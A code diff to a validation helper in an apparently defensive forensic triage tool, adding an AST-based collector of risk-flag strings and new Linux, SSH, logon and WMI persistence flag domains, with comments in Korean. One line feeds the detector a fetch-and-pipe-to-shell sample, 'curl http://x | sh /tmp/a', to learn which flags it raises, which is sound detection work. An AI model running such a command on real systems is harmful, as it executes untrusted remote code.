@@ -14,7 +14,7 @@ import inspect
 import textwrap
 from collections.abc import Callable, Iterator
 
-from rapidtriage.artifacts import cloud_sync, p2p
+from rapidtriage.artifacts import cloud_sync, linux, p2p
 from rapidtriage.artifacts.windows import (
     browser,
     eventlog,
@@ -124,6 +124,36 @@ def literal_field_values(producer: Callable, key: str) -> set[str]:
         if isinstance(field, ast.Constant) and field.value == key
         for result in _choices(value)
     )
+
+
+def _field_strings(producer: Callable, key: str) -> set[str]:
+    """``key`` 에 쓰이는 문자열. 딕셔너리 항목이든 키워드 인자든 본다.
+
+    ``literal_field_values`` 와 다른 점은 **담는 그릇 안까지 들어간다**는 것이다.
+    표시는 보통 조건 뒤의 튜플·리스트로 들어간다.
+
+        risk_flags=("ssh-password-saved",) if fields["password_saved"] else ()
+        "risk_flags": ["ssh-password-saved"] if saved else []
+
+    리터럴만 읽으면 그 둘은 빈손으로 끝나고, 멀쩡한 규칙이 "수집기가 내지 않는 값과
+    비교한다"고 잘못 지목된다.
+    """
+    found: set[str] = set()
+    for node in _nodes(producer):
+        if isinstance(node, ast.Dict):
+            values = [
+                value
+                for field, value in zip(node.keys, node.values)
+                if isinstance(field, ast.Constant) and field.value == key
+            ]
+        elif isinstance(node, ast.Call):
+            values = [keyword.value for keyword in node.keywords if keyword.arg == key]
+        else:
+            continue
+        for value in values:
+            for arm in _choices(value):
+                found |= _strings(ast.walk(arm))
+    return found
 
 
 def _returns(producer: Callable) -> set[str]:
@@ -241,6 +271,12 @@ def collector_values() -> Domains:
         )
     )
 
+    # PuTTY(레지스트리)와 WinSCP(ini)가 각자 같은 표시를 단다. 손으로 적지 않고 양쪽
+    # 소스에서 읽는다 — 한쪽만 적으면 다른 쪽이 늘어났을 때 목록이 조용히 낡는다.
+    ssh_session_flags = _field_strings(registry_depth.ssh_client_rows, "risk_flags") | _field_strings(
+        system_extras.parse_winscp_ini, "risk_flags"
+    )
+
     # _client_of classifies paths; the eMule collector supplies the client
     # positionally when building its part.met transfer record.
     clients = _returns(p2p._client_of)
@@ -252,6 +288,29 @@ def collector_values() -> Domains:
         )
     )
     confidence = inspect.signature(cloud_sync.CloudSyncCollector.record).parameters["confidence"].default
+    # WMI 영속화 행의 marker_class 는 이 짝 목록의 왼쪽 이름이 그대로 들어간다
+    # (system.py 의 candidate 조립). 규칙은 casefold 해서 비교하므로 normalize 가
+    # 대소문자를 맞춘다.
+    wmi_markers = {name for name, _ in system.WMI_PERSISTENCE_CLASS_MARKERS}
+
+    # 리눅스·로그온 세션 표시는 전부 함수가 만든다. 함수를 직접 불러 받는다 —
+    # 목록을 베껴 적으면 수집기가 늘어난 날 이 파일만 옛날 것이 된다.
+    logon_flags = set(
+        eventlog.logon_session_risk_flags("10", "198.51.100.9", ["4624", "4634", "4672", "4778"])
+    ) | set(eventlog.logon_session_risk_flags("3", "", ["4624"]))
+    linux_user_flags = set(linux.linux_user_risk_flags(uid="0", shell="/bin/bash")) | set(
+        linux.linux_user_risk_flags(uid="1000", shell="/usr/sbin/nologin")
+    )
+    linux_command_flags = set(linux.command_risk_flags("curl http://x | sh /tmp/a"))
+    linux_auth_flags = {
+        flag
+        for event_type, _ in linux.AUTH_PATTERNS
+        for flag in linux.auth_log_risk_flags({"event_type": event_type, "command": "/tmp/a"})
+    }
+    # 기본 계정 이름은 규칙이 직접 적는다(root 를 뺀다). 수집기는 passwd 를 그대로 읽으므로
+    # 이름의 목록이 없다 — 리눅스가 정한 이름이다.
+    linux_account_names = {"root"}
+
     parse_errors = literal_field_values(system_extras.collect_walk_dispatched, "parse_status")
     wallet_status = parse_errors | literal_field_values(system_extras.electrum_wallet_record, "parse_status")
     ssh_status = (
@@ -281,7 +340,18 @@ def collector_values() -> Domains:
         ("hosts-entry", "risk_flags"): hosts_flags,
         ("windows-privilege-assignment", "risk_flags"): privilege_flags,
         ("third-party-remote-control-artifact", "risk_flags"): remote_flags,
-        "risk_flags": privilege_flags | remote_flags | hosts_flags,
+        ("ssh-client-session", "risk_flags"): ssh_session_flags,
+        "risk_flags": privilege_flags
+        | remote_flags
+        | hosts_flags
+        | ssh_session_flags
+        | logon_flags
+        | linux_user_flags
+        | linux_command_flags
+        | linux_auth_flags,
+        ("linux-user-profile", "user"): linux_account_names,
+        ("wmi-persistence-candidate", "marker_class"): wmi_markers,
+        ("wmi-persistence-candidate", "entry_name"): wmi_markers,
         "channel_family": {family for _, family in eventlog.CHANNEL_FAMILY_HINTS} | _returns(eventlog.channel_family),
         "evtx_record_state": {
             eventlog.EVTX_RECORD_STATE_LIVE,
